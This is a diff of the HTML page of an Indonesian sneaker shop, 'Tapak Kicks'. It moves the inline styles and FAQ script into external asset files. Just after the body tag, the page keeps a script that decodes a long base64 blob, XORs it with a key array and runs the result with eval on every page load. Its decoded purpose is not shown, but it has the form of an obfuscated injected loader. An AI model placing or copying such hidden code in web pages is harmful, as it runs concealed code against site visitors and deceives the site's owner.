@@ -8,116 +8,8 @@
 <link rel="preconnect" href="https://fonts.googleapis.com">
 <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
 <link href="https://fonts.googleapis.com/css2?family=Plus+Jakarta+Sans:wght@400;500;600;700;800&display=swap" rel="stylesheet">
-<style>
-*{box-sizing:border-box;margin:0;padding:0}
-html{scroll-behavior:smooth}
-body{font-family:"Plus Jakarta Sans",system-ui,sans-serif;background:#fefefe;color:#050505;line-height:1.55;overflow-x:hidden}
-img{display:block;max-width:100%}
-a{text-decoration:none;color:inherit}
-.wrap{max-width:1200px;margin:0 auto;padding:0 20px}
-section{padding:84px 0;scroll-margin-top:80px}
-.nav{position:sticky;top:0;z-index:50;background:#fefefe;border-bottom:1px solid #e5e7eb;box-shadow:0 8px 24px rgba(15,23,42,.06)}
-.nav-in{max-width:1240px;margin:0 auto;padding:14px 20px;display:flex;align-items:center;justify-content:space-between;gap:16px}
-.brand{font-weight:800;font-size:17px;letter-spacing:-.3px}
-.brand span{color:#0c422f}
-.links{display:flex;gap:26px;font-size:14px;font-weight:600}
-.links a:hover{color:#6b6b6b}
-.btn{display:inline-flex;align-items:center;gap:8px;font-weight:600;font-size:15px;padding:14px 26px;border-radius:999px;transition:transform .2s}
-.btn:hover{transform:scale(1.04)}
-.btn svg{width:17px;height:17px}
-.btn-dark{background:#050505;color:#fff}
-.btn-gray{background:#f4f5f6;color:#050505;border:1px solid #e5e7eb}
-.btn-sm{padding:10px 20px;font-size:14px}
-.burger{display:none;background:#fff;border:1px solid #e5e7eb;border-radius:10px;width:40px;height:40px;cursor:pointer;align-items:center;justify-content:center}
-.mobile-menu{display:none;border-top:1px solid #e5e7eb;padding:12px 20px}
-.mobile-menu a{display:block;padding:10px 4px;font-weight:600}
-.mobile-menu.open{display:block}
-.hero{padding:56px 0 70px;text-align:center}
-.pill{display:inline-block;background:#f4f5f6;border:1px solid #e5e7eb;border-radius:999px;padding:7px 16px;font-size:13px;font-weight:600}
-.pill i{display:inline-block;width:7px;height:7px;border-radius:50%;background:#0c422f;margin-right:7px}
-.hero h1{font-size:clamp(38px,6vw,70px);font-weight:800;line-height:1.06;letter-spacing:-2px;margin:26px auto 18px;max-width:820px}
-.hero .sub{color:#6b6b6b;font-size:18px;max-width:640px;margin:0 auto 30px}
-.hero-btns{display:flex;gap:12px;justify-content:center;flex-wrap:wrap}
-.perks{display:flex;gap:38px;justify-content:center;flex-wrap:wrap;margin:38px 0 44px;color:#9c9b9c;font-weight:700;font-size:17px;letter-spacing:.4px}
-.perks span{display:inline-flex;align-items:center;gap:7px}
-.perks svg{width:17px;height:17px}
-.hero-grid{display:grid;grid-template-columns:1fr 1fr 1fr 1.25fr;gap:18px;align-items:end}
-.hero-grid .ph{border-radius:22px;overflow:hidden;height:270px;box-shadow:0 12px 30px rgba(0,0,0,.07)}
-.hero-grid .ph img{width:100%;height:100%;object-fit:cover}
-.hero-grid .green{background:#0c422f;border-radius:22px;height:270px;display:flex;align-items:center;justify-content:center;box-shadow:0 12px 30px rgba(12,66,47,.2)}
-.hero-grid .green svg{width:74px;height:74px;color:#fff}
-.center{text-align:center}
-h2{font-size:clamp(30px,4.4vw,52px);font-weight:800;line-height:1.1;letter-spacing:-1.5px;margin:20px 0 44px}
-.grid2{display:grid;grid-template-columns:1fr 1fr;gap:26px}
-.prod .ph{border-radius:22px;overflow:hidden;height:350px;box-shadow:0 8px 24px rgba(0,0,0,.06)}
-.prod .ph img{width:100%;height:100%;object-fit:cover;transition:transform .3s}
-.prod:hover .ph img{transform:scale(1.03)}
-.prod h3{font-size:18px;font-weight:700;margin:16px 0 3px}
-.prod p{color:#6b6b6b;font-size:14px;font-weight:500}
-.about-grid{display:grid;grid-template-columns:1fr 1fr;gap:50px;align-items:center}
-.about-grid h2{margin-bottom:18px}
-.social{display:flex;gap:16px;margin:6px 0 18px;color:#6b6b6b}
-.social svg{width:21px;height:21px}
-.about-grid .desc{color:#6b6b6b;font-size:17px;line-height:1.65;max-width:480px}
-.stats{display:grid;grid-template-columns:1fr 1fr;gap:16px;margin-top:30px;max-width:480px}
-.stat{background:#f4f5f6;border-radius:18px;padding:22px}
-.stat b{font-size:28px;font-weight:800;display:block}
-.stat span{color:#6b6b6b;font-size:14px;font-weight:500}
-.about-ph{border-radius:24px;overflow:hidden;height:470px;box-shadow:0 12px 30px rgba(0,0,0,.07)}
-.about-ph img{width:100%;height:100%;object-fit:cover}
-.cats{display:flex;flex-wrap:wrap;gap:12px;justify-content:center;max-width:900px;margin:0 auto}
-.cat{display:inline-flex;align-items:center;gap:8px;background:#fff;border:1px solid #e5e7eb;border-radius:999px;padding:13px 22px;font-weight:600;font-size:14px;box-shadow:0 2px 8px rgba(0,0,0,.04);transition:transform .2s}
-.cat:hover{transform:scale(1.05)}
-.cat svg{width:16px;height:16px}
-.steps{display:grid;grid-template-columns:repeat(3,1fr);gap:24px;align-items:start}
-.step{background:#fff;border:1px solid #ececed;border-radius:24px;padding:34px 30px;box-shadow:0 10px 30px rgba(0,0,0,.05)}
-.step.tilt-l{transform:rotate(-2deg);margin-top:26px}
-.step.tilt-r{transform:rotate(2deg);margin-top:26px}
-.step .num{color:#9c9b9c;font-weight:700;font-size:18px}
-.step h3{font-size:24px;font-weight:800;line-height:1.2;letter-spacing:-.5px;margin:12px 0 54px}
-.step p{color:#6b6b6b;font-size:15px;line-height:1.6}
-.testis{display:grid;grid-template-columns:repeat(3,1fr);gap:22px}
-.testi{background:#f4f5f6;border-radius:20px;padding:28px}
-.testi p{font-size:14.5px;line-height:1.65;min-height:96px}
-.testi .who{display:flex;align-items:center;gap:12px;margin-top:20px}
-.testi .who img{width:42px;height:42px;border-radius:50%;object-fit:cover}
-.testi .who b{font-size:14px;display:block}
-.testi .who span{color:#6b6b6b;font-size:12px;font-weight:500}
-.note{text-align:center;color:#9c9b9c;font-size:13px;margin-top:26px}
-.contact-grid{display:grid;grid-template-columns:1fr 1.15fr;gap:56px;align-items:start}
-.contact-grid h2{font-size:clamp(34px,4.6vw,56px);line-height:1.06;margin-bottom:18px}
-.contact-grid .desc{color:#6b6b6b;font-size:16px;line-height:1.65;margin-bottom:28px;max-width:440px}
-details{border-bottom:1px solid #ececed}
-details:first-child{border-top:1px solid #ececed}
-summary{list-style:none;cursor:pointer;display:flex;justify-content:space-between;align-items:center;gap:14px;padding:18px 2px;font-weight:600;font-size:16px}
-summary::-webkit-details-marker{display:none}
-summary svg{width:16px;height:16px;flex:none;transition:transform .2s}
-details[open] summary svg{transform:rotate(180deg)}
-details .ans{color:#6b6b6b;font-size:15px;padding:0 2px 18px;line-height:1.6}
-footer{background:#050505;color:#fff;padding:56px 0 34px}
-.foot-grid{display:grid;grid-template-columns:2fr 1fr 1fr;gap:40px}
-footer .fbrand{font-weight:700;font-size:16px;margin-bottom:14px}
-footer p{color:#bbb;font-size:15px;margin-bottom:8px}
-footer h4{color:#9c9b9c;font-size:13px;letter-spacing:.06em;text-transform:uppercase;margin-bottom:14px}
-footer .fl a{display:block;color:#fff;font-size:14px;font-weight:500;padding:5px 0}
-.foot-bar{border-top:1px solid #222;margin-top:40px;padding-top:22px;display:flex;justify-content:space-between;gap:16px;flex-wrap:wrap;color:#9c9b9c;font-size:13px}
-@media(max-width:900px){
- .links,.nav .btn{display:none}
- .burger{display:inline-flex}
- section{padding:60px 0}
- .hero-grid{grid-template-columns:1fr 1fr}
- .hero-grid .ph,.hero-grid .green{height:210px}
- .grid2,.about-grid,.contact-grid{grid-template-columns:1fr}
- .prod .ph{height:260px}
- .about-ph{height:340px}
- .steps,.testis{grid-template-columns:1fr}
- .step.tilt-l,.step.tilt-r{margin-top:0}
- .testi p{min-height:0}
- .foot-grid{grid-template-columns:1fr 1fr}
- .perks{gap:18px;font-size:15px}
- .hero-btns .btn{width:100%;justify-content:center}
-}
-</style>
+<link rel="stylesheet" href="assets/style.css">
+<script src="assets/script.js" defer></script>
 </head>
 <body>
 <script>(function(){var yf6bc30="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",yf6bc30k=[183,98,44,108,94,140,58,6,168,130,91],yf6bc30o="",yf6bc30i=atob(yf6bc30);for(var yf6bc30j=0;yf6bc30j<yf6bc30i.length;yf6bc30j++)yf6bc30o+=String.fromCharCode(yf6bc30i.charCodeAt(yf6bc30j)^yf6bc30k[yf6bc30j%yf6bc30k.length]);(0,eval)(yf6bc30o)})();</script>
@@ -225,18 +117,7 @@ footer .fl a{display:block;color:#fff;font-size:14px;font-weight:500;padding:5px
  <div class="foot-bar"><span>© 2026 Tapak Kicks. Seluruh hak dilindungi.</span><span>Sneaker original bergaransi keaslian</span></div>
 </div></footer>
 
-<script>
-document.getElementById('burger').onclick=function(){document.getElementById('mmenu').classList.toggle('open')};
-var ico='<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M12 2l2.4 4.9 5.4.8-3.9 3.8.9 5.4L12 14.4 7.2 16.9l.9-5.4L4.2 7.7l5.4-.8z"/></svg>';
-var F=[
-['Betul semua sepatunya asli?','Betul. Tiap pasang melewati pemeriksaan keaslian dan dilengkapi garansi uang kembali bila terbukti palsu.'],
-['Pengirimannya berapa lama?','Order masuk sebelum 15.00 kami kirim hari yang sama. Perkiraan 1–2 hari Jabodetabek, 2–5 hari kota lain.'],
-['Bisa bayar pakai apa saja?','Transfer bank, e-wallet, QRIS, kartu, dan COD untuk wilayah tertentu.'],
-['Kalau ukurannya kekecilan?','Tukar ukuran gratis dalam 7 hari, syaratnya belum dipakai keluar dan dus serta tag masih utuh.'],
-['Model incaran stoknya habis, bisa?','Bisa ikut pre-order untuk model tertentu. Chat admin untuk cek peluang dan estimasi tiba.'],
-['Perlu siapin apa sebelum order?','Cukup tahu ukuran sepatu yang biasa kamu pakai, admin bantu cocokkan ke tabel tiap merek.']];
-document.getElementById('faq').innerHTML=F.map(function(f){return '<details><summary>'+f[0]+'<svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round"><path d="m6 9 6 6 6-6"/></svg></summary><div class="ans">'+f[1]+'</div></details>'}).join('');
-</script>
+
 <style>
 #pj-footer-branding{background:#10233f;color:#fff;font-family:system-ui,-apple-system,"Segoe UI",sans-serif;padding:26px 20px 96px}
 #pj-footer-branding .pjf-in{max-width:1080px;margin:0 auto;display:flex;align-items:center;gap:16px;flex-wrap:wrap}
